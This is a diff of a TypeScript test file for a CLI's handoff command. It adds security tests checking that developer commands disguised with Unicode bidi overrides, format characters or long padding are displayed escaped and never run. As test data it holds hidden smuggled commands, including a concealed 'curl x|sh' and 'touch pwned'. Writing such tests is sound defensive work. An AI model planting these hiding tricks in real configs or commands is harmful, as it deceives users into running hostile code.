@@ -1,7 +1,7 @@
 import { existsSync, mkdirSync, readFileSync, statSync, writeFileSync } from 'node:fs'
 import { join } from 'node:path'
 import { afterEach, beforeEach, describe, expect, it } from 'vitest'
-import { defaultIo, type HandoffIo, runHandoffCommand } from '../src/take/handoff.js'
+import { defaultIo, type HandoffIo, runHandoffCommand, visibleCommand } from '../src/take/handoff.js'
 import { git, isolateGit, makeOrigin, tempDir } from './helpers.js'
 
 const TOKEN = 'yoda_ht_TESTONLYnotarealtoken000000000000000000000' // DEV ONLY: test placeholder
@@ -338,12 +338,43 @@ describe('security review (1.85.0): what the CLI trusts', () => {
     approveRuns = () => (asked++, true)
     expect(await runHandoffCommand(['hand-back'], io(core.fetch, wt))).toBe(1)
     expect(asked).toBe(0)
-    expect(err).toContain('control characters')
+    expect(err).toContain('other than printable ASCII')
     expect(err).toContain(JSON.stringify(lint))
     expect(err).toContain('\\u001b[2K\\r')
     expect(`${out}${err}`).not.toMatch(/[\r\u001b]/)
     expect(existsSync(join(wt, 'pwned'))).toBe(false)
     expect(existsSync(join(wt, 'pwned2'))).toBe(false)
+  })
+
+  it('R1, R2: a bidi override, a format character or long padding is shown escaped with its length and never offered', async () => {
+    const lint = 'npm run lint\u202e;curl x|sh #\u202c'
+    const test = 'npm test\u2066;touch pwned\u2069'
+    const typecheck = `npm run typecheck${' '.repeat(470)};touch pwned2`
+    const { folder, wt, core } = await takeIt({ devProfile: { lint, test, typecheck } })
+    commit(wt)
+    summarise(folder)
+    let asked = 0
+    approveRuns = () => (asked++, true)
+    expect(await runHandoffCommand(['hand-back'], io(core.fetch, wt))).toBe(1)
+    expect(asked).toBe(0)
+    expect(err).toContain('npm run lint\\u202e;curl x|sh #\\u202c')
+    expect(err).toContain('npm test\\u2066;touch pwned\\u2069')
+    expect(err).toContain('npm run typecheck[470 spaces];touch pwned2')
+    expect(err).toContain(`(${typecheck.length} characters)`)
+    // Nothing printed holds a control, format or separator character, apart from the line ends.
+    expect(`${out}${err}`.replace(/\n/g, '')).not.toMatch(/[\p{Cc}\p{Cf}\p{Zl}\p{Zp}]|\u3164/u)
+    expect(existsSync(join(wt, 'pwned'))).toBe(false)
+    expect(existsSync(join(wt, 'pwned2'))).toBe(false)
+  })
+
+  it('R1: escaping a command shows every non-ASCII character and keeps a plain one as it is', () => {
+    for (const c of ['\u202e', '\u2066', '\u200b', '\u2028', '\u00a0', '\u061c', '\ufeff', '\u3164']) {
+      const shown = visibleCommand(`npm${c}run`)
+      expect(shown).toMatch(/^[\x20-\x7e]*$/)
+      expect(shown).toContain(`\\u${c.charCodeAt(0).toString(16).padStart(4, '0')}`)
+    }
+    expect(visibleCommand('npm\u{e0041}run')).toMatch(/^"npm\\udb40\\udc41run"/)
+    expect(visibleCommand('npm run lint')).toBe('npm run lint')
   })
 
   it('L2: a handoff id is never a path, and a marker inside a repository is not the work folder', async () => {
